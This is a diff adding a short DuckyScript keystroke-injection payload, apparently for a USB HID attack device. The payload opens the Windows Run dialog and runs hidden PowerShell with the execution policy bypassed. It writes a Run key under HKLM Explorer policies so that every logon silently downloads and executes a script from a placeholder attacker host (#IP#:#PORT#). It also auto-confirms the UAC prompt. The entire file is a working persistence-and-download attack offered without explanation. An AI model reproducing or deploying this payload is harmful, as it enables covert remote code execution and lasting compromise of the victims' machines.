@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "reg add
+STRING  'HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run' /v S /t REG_SZ /d
+STRING  "powershell -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString('http://#IP#:#PORT#/s.ps1'))" /f"
+ENTER
+DELAY 2500
+ALT y
